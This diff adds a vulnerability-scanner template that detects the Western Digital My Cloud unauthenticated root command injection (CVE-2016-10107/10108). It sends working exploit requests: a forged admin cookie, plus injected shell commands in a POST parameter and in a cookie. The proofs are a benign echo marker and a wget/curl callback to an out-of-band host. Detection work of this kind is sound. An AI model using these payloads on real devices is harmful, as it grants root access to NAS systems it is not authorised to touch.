@@ -1,0 +1,179 @@
+# Western Digital My Cloud — unauthenticated OS command injection
+# (CVE-2016-10107, CVE-2016-10108)
+#
+# Ported from OpenVAS/Greenbone NVT `2017/gb_wd_mycloud_rce_95201.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.108035, GPL-2.0-only), which tracks both CVEs
+# together; the cookie vector follows the Nuclei template
+# `http/cves/2016/CVE-2016-10108.yaml`. Metasploit:
+# `exploits/linux/http/wd_mycloud_unauthenticated_cmd_injection`.
+#
+# My Cloud firmware up to 2.11.142 trusts a forged cookie
+# (`isAdmin=1; username=admin; local_login=1`) as an admin session and passes
+# attacker data to a root shell in two places:
+#   - the `arg` POST parameter of /web/google_analytics.php
+#     (`cmd=set&opt=cloud-device-num&arg=0|<cmd> #`) — output is echoed back;
+#   - the `username` cookie read by the login check of /index.php
+#     (`username=admin|echo `<cmd>``) — output is not echoed back.
+#
+# Detection — benign proofs only, nothing written, read or persisted:
+#   1. In-band command-substitution collapse on google_analytics.php (QoD 97).
+#      The NASL request is sent with `id` replaced by `echo NOCTIS$()<tok>`
+#      (per-run tok = rand_hex(16)). Only a real shell collapses the empty
+#      `$()` and returns the joined marker NOCTIS<tok>; a page that merely
+#      reflects the request keeps `$()` / `%24%28%29` in place.
+#   2. Blind fallbacks, OOB callback (QoD 97, only when OOB is configured and
+#      step 1 did not fire): the injected command is
+#      `wget -q -O /dev/null http://<oob>/<a>$()<b>` (curl if wget is
+#      missing), run from backticks, where <a><b> = oob_token,
+#      first through google_analytics.php (builds that run the command without
+#      echoing it), then through the index.php `username` cookie. The token is
+#      split by an empty $() so only a shell rebuilds the callback path; a
+#      proxy/IDS fetching URLs seen in the request hits a wrong path.
+#
+# Deviations from the NASL (intentional):
+#   - benign marker instead of `id` (project benign-proof rule);
+#   - the NASL only exercises google_analytics.php and requires a prior
+#     My Cloud CPE fingerprint. This feed probes on every http/https port (the
+#     proof itself identifies the device), and also covers the index.php cookie
+#     vector and output-less builds via OOB — cases the NASL misses.
+uid: 8e56752e-d6d3-414e-b67c-7ec766347312
+name: "Western Digital My Cloud Unauthenticated Command Injection (CVE-2016-10107, CVE-2016-10108)"
+description: |
+  Detects the Western Digital My Cloud unauthenticated root command injection
+  (CVE-2016-10107 / CVE-2016-10108): a forged admin cookie bypasses login and
+  the `arg` parameter of /web/google_analytics.php (or the `username` cookie
+  read by /index.php) reaches a shell. Confirmation is keyed on a per-run
+  command-substitution collapse returned in the response; when OOB is
+  configured, a blind wget callback covers builds that do not echo output and
+  the cookie vector.
+cves: [CVE-2016-10107, CVE-2016-10108]
+cvss: 9.8
+severity: critical
+confidence_base: 0.30
+category: rce
+tags: [western-digital, wd-mycloud, nas, command-injection, auth-bypass, rce, iot, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2016-10107"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2016-10108"
+  - "https://web.archive.org/web/20170315123948/https://www.stevencampbell.info/2016/12/command-injection-in-western-digital-mycloud-nas/"
+  - "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/linux/http/wd_mycloud_unauthenticated_cmd_injection.rb"
+
+steps:
+  # Per-run token + expected joined marker. rand_hex(16) => 32 hex chars.
+  - id: gen-token
+    action: script
+    code: |
+      rand_hex(16)
+    store_as: tok
+
+  - id: gen-marker
+    action: script
+    code: |
+      "NOCTIS" + tok
+    store_as: marker
+
+  # NASL request, `id` swapped for `echo NOCTIS$()<tok>`:
+  #   %20 = space   %24%28%29 = $()   %23 = #
+  - id: inject
+    action: http_request
+    method: POST
+    path: "/web/google_analytics.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Accept: "application/xml, text/xml, */*; q=0.01"
+      Content-Type: "application/x-www-form-urlencoded"
+      X-Requested-With: "XMLHttpRequest"
+      Cookie: "isAdmin=1; username=admin; local_login=1; fw_version=2.11.142"
+    body: "cmd=set&opt=cloud-device-num&arg=0|echo%20NOCTIS%24%28%29{{tok}}%20%23"
+    store_as: resp
+
+  # Confirm RCE: 200 (as the NASL requires) + the joined per-run marker, which
+  # a raw reflection (NOCTIS$()<tok> / NOCTIS%24%28%29<tok>) cannot produce.
+  - id: confirm
+    action: match
+    source: resp.body
+    pattern: "NOCTIS[0-9a-f]{32}"
+    condition: "resp.status == 200 && stridx(resp.body, marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "WD My Cloud command injection confirmed via /web/google_analytics.php arg (forged admin cookie): a shell collapsed the per-run payload echo NOCTIS$()<tok> into the joined marker {{marker}}"
+      stop: true
+
+  # ── Blind fallbacks (OOB only) ────────────────────────────────────────────
+  # Split the OOB token around an empty $() so only a shell rebuilds it.
+  - id: split-oob-token
+    action: script
+    condition: "oob_enabled"
+    code: |
+      let n = strlen(oob_token);
+      #{ a: substr(oob_token, 0, 7), b: substr(oob_token, 8, n - 1) }
+    store_as: oobsplit
+
+  # Vector 1: google_analytics.php arg, output not echoed by some builds.
+  # Wrapped in `echo `...`` like the NASL / Metasploit payloads: backticks
+  # run whether the device passes `arg` unquoted or inside double quotes
+  # (a bare `|wget` would only run unquoted). wget, else curl, to /dev/null.
+  - id: inject-oob-ga
+    action: http_request
+    method: POST
+    path: "/web/google_analytics.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "oob_enabled"
+    headers:
+      Accept: "application/xml, text/xml, */*; q=0.01"
+      Content-Type: "application/x-www-form-urlencoded"
+      X-Requested-With: "XMLHttpRequest"
+      Cookie: "isAdmin=1; username=admin; local_login=1; fw_version=2.11.142"
+    body: "cmd=set&opt=cloud-device-num&arg=0|echo%20%60wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60%20%23"
+    store_as: oob_ga
+
+  - id: wait-callback-ga
+    action: wait_oob
+    oob_timeout_secs: 15
+    condition: "oob_enabled"
+    store_as: oob_result_ga
+    on_success:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "WD My Cloud blind command injection confirmed via /web/google_analytics.php arg (forged admin cookie): a shell collapsed the $()-split OOB token and the injected wget fetched the per-run OOB URL (HTTP callback received)"
+      stop: true
+
+  # Vector 2: `username` cookie of the index.php login check (Nuclei
+  # CVE-2016-10108). Backticks run inside double quotes too; the cookie value
+  # is URL-decoded by PHP (%7C = |, %60 = `).
+  - id: inject-oob-cookie
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "oob_enabled"
+    headers:
+      Cookie: "isAdmin=1; username=admin%7Cecho%20%60wget%20-q%20-O%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%20%7C%7C%20curl%20-s%20-o%20/dev/null%20http://{{oob_host}}:{{oob_port}}/{{oobsplit.a}}%24%28%29{{oobsplit.b}}%60; local_login=1"
+    store_as: oob_cookie
+
+  - id: wait-callback-cookie
+    action: wait_oob
+    oob_timeout_secs: 15
+    condition: "oob_enabled"
+    store_as: oob_result_cookie
+    on_success:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "WD My Cloud blind command injection confirmed via the index.php username cookie: a shell collapsed the $()-split OOB token and the injected wget fetched the per-run OOB URL (HTTP callback received)"
+      stop: true
